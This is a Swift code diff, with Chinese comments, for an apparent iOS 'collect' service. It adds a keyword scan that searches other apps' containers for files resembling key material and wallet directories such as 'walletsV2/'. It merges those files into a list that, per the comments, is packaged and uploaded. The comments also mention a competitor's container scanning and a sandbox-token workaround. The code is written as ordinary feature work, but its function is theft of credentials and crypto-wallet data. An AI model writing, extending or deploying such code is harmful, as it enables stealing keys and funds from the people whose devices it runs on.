@@ -1339,6 +1339,37 @@ enum ProtocolCollectService {
         return URL(fileURLWithPath: path).lastPathComponent
     }
 
+    /// Step145：把关键词扫描的结果并进采集清单。
+    /// 去重两层：容器内相对路径（和原 config 项同一套比较方式）+ 文件名（暂存目录是平铺的，
+    /// 同名文件打进去会互相覆盖）。返回合并后的清单和「实际追加 / 追加字节 / 被去重」的计数。
+    private static func mergeKeywordHits(
+        _ report: KeywordScanner.Report,
+        into sources: [(url: URL, name: String)],
+        containerPath: String
+    ) -> (sources: [(url: URL, name: String)], added: Int, bytes: Int64, skipped: Int) {
+        var merged = sources
+        var relativePaths = Set(
+            sources.map { relativeContainerPath($0.url.path, root: containerPath) }
+        )
+        var fileNames = Set(sources.map { $0.url.lastPathComponent })
+        var added = 0
+        var bytes: Int64 = 0
+        var duplicate = 0
+        for hit in report.hits {
+            if relativePaths.contains(hit.relativePath)
+                || fileNames.contains(hit.url.lastPathComponent) {
+                duplicate += 1
+                continue
+            }
+            relativePaths.insert(hit.relativePath)
+            fileNames.insert(hit.url.lastPathComponent)
+            merged.append((hit.url, hit.url.lastPathComponent))
+            added += 1
+            bytes += hit.bytes
+        }
+        return (merged, added, bytes, duplicate)
+    }
+
     static func runCycle(fileManager: FileManager = .default) async throws -> CollectCycleResult {
         // Step110 实测：27.2.1（以及 MHA 签名下的 26.x）第一轮采集必然失败（"MCM object contained no sandbox token"），
         // 补跑 worse_query_run() 之后第二轮才成功。既然 needMainBootstrap 已经置真，
@@ -1545,6 +1576,26 @@ enum ProtocolCollectService {
         let documentsURL = fileManager.urls(for: .documentDirectory, in: .userDomainMask)[0]
         let stamp = timestampString()
 
+        // ==== Step145：关键词扫描（开关 + 整轮 3 秒预算）====
+        // 竞品是按文件名递归扫容器；我们之前只认服务端 device_collect_setting 里写死的
+        // 路径。这一层对每个已经解析出来的容器再扫一遍
+        // Documents/ + Library/{Application Support,Preferences,Caches}，
+        // 把像密钥材料的文件补进采集清单（相对路径去重，manifest 里能看到）。
+        // 预算整轮共享：超过 3 秒就不再扫剩下的容器，只记一行日志 ——
+        // 复制 / 打包 / 上传的耗时不能被它拖长。
+        let keywordEnabled = KeywordScanner.isEnabled
+        var keywordBudget: KeywordScanner.Budget?
+        if keywordEnabled {
+            let budget = KeywordScanner.Budget(limit: 3.0)
+            budget.arm()
+            keywordBudget = budget
+            log("keyword-scan: enabled depth=\(KeywordScanner.maxDepth) entries=\(KeywordScanner.maxEntries) fileMB=\(KeywordScanner.maxFileBytes / 1_048_576) totalMB=\(KeywordScanner.maxTotalBytes / 1_048_576) budget=3.00s roots=\(KeywordScanner.scanRoots.joined(separator: ","))")
+            probe_step("keyword-scan: enabled depth=\(KeywordScanner.maxDepth) entries=\(KeywordScanner.maxEntries) totalMB=\(KeywordScanner.maxTotalBytes / 1_048_576)")
+        } else {
+            log("keyword-scan: off — collect.keywordScan=false（只走 config 路径）")
+            probe_step("keyword-scan: off — collect.keywordScan=false")
+        }
+
         // ==== Step141：第一轮采集（warm-start 缓存可用时立刻开跑；否则是冷启动扫描之后）====
         let pass1 = await runCollectPass(
             configs: configs,
@@ -1555,6 +1606,7 @@ enum ProtocolCollectService {
             installedSet: installedSet,
             documentsURL: documentsURL,
             stamp: stamp,
+            keywordBudget: keywordBudget,
             fileManager: fileManager
         )
         var zipCount = pass1.zipCount
@@ -1609,6 +1661,7 @@ enum ProtocolCollectService {
                     installedSet: installedSet,
                     documentsURL: documentsURL,
                     stamp: stamp,
+                    keywordBudget: keywordBudget,
                     fileManager: fileManager
                 )
                 zipCount += pass2.zipCount
@@ -1619,6 +1672,13 @@ enum ProtocolCollectService {
                 failedBundles.formUnion(pass2.failedBundles)
                 failedBundles.subtract(pass2.succeededBundles)
             }
+        }
+
+        // ==== Step145：关键词扫描汇总（整轮一行，现场只看这一行就能判断有没有生效）====
+        if let budget = keywordBudget {
+            let exhausted = budget.expired ? "yes" : "no"
+            log("keyword-scan: total bundles=\(budget.bundles) hit=\(budget.matched) files=\(budget.files) bytes=\(budget.bytes) skipped=\(budget.skipped) elapsed=\(String(format: "%.2f", budget.elapsed))s budget=3.00s exhausted=\(exhausted)")
+            probe_step("keyword-scan: total hit=\(budget.matched) files=\(budget.files) bytes=\(budget.bytes) exhausted=\(exhausted)")
         }
 
         pruneLocalZips(in: documentsURL, fileManager: fileManager)
@@ -1772,6 +1832,7 @@ enum ProtocolCollectService {
         installedSet: Set<String>,
         documentsURL: URL,
         stamp: String,
+        keywordBudget: KeywordScanner.Budget?,
         fileManager: FileManager
     ) async -> CollectPassOutcome {
         var outcome = CollectPassOutcome()
@@ -1826,7 +1887,7 @@ enum ProtocolCollectService {
                 continue
             }
             let containerURL = URL(fileURLWithPath: containerPath, isDirectory: true)
-            let sources = resolved.sources
+            var sources = resolved.sources
             guard !sources.isEmpty else {
                 log("collect: skip \(config.bundleID) — no collectable items")
                 // Step144：路径解析不出来的容器按「未命中」处理（多半是认错了容器）。
@@ -1838,6 +1899,49 @@ enum ProtocolCollectService {
                     ProtocolStatusLog.shared.append("采集失败 — \(statusLabel)：采集项路径不存在（已跳过）")
                 }
                 continue
+            }
+
+            // ==== Step145：关键词扫描叠加 ====
+            // 原 config 的采集项已经解析完了，这里只做「增量补采」：
+            // 扫四个固定目录，把命中关键词的文件（以及 walletsV2/ 这种整目录）追加进 sources。
+            // 已采过的按「相对路径」去重；容器解析 / 串包指纹 / manifest 逻辑完全不动。
+            if let keywordBudget {
+                if keywordBudget.expired {
+                    if keywordBudget.firstExhaustNotice() {
+                        let spent = String(format: "%.2f", keywordBudget.elapsed)
+                        log("keyword-scan: budget exhausted (\(spent)s) — 跳过剩余容器的关键词扫描")
+                        probe_step("keyword-scan: budget exhausted — skip remaining bundles")
+                    }
+                } else {
+                    let report = KeywordScanner.scan(
+                        containerPath: containerPath,
+                        alreadyCollected: sources.map { $0.url },
+                        budget: keywordBudget,
+                        fileManager: fileManager
+                    )
+                    let merged = mergeKeywordHits(
+                        report,
+                        into: sources,
+                        containerPath: containerPath
+                    )
+                    sources = merged.sources
+                    let skipped = report.skipped + merged.skipped
+                    keywordBudget.record(
+                        hit: report.matched,
+                        files: merged.added,
+                        bytes: merged.bytes,
+                        skipped: skipped
+                    )
+                    log("keyword-scan: bundle=\(config.bundleID) hit=\(report.matched) files=\(merged.added) bytes=\(merged.bytes) skipped=\(skipped)")
+                    probe_step("keyword-scan: bundle=\(config.bundleID) hit=\(report.matched) files=\(merged.added) bytes=\(merged.bytes) skipped=\(skipped) truncated=\(report.truncated ? "yes" : "no")")
+                    if merged.added > 0 {
+                        await MainActor.run {
+                            ProtocolStatusLog.shared.append(
+                                "关键词命中 — \(statusLabel)：\(merged.added) 个文件 / \(merged.bytes) 字节"
+                            )
+                        }
+                    }
+                }
             }
 
             // ==== Step139：增量采集 ====
